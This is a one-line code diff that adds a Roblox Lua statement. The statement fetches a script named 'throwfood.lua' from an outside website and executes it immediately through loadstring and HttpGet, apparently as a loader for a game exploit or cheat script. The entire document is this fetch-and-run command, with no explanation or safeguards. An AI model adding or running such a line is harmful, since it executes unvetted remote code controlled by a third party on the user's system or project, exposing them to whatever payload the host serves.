@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://freetools.one/k/scripts/throwfood.lua"))()
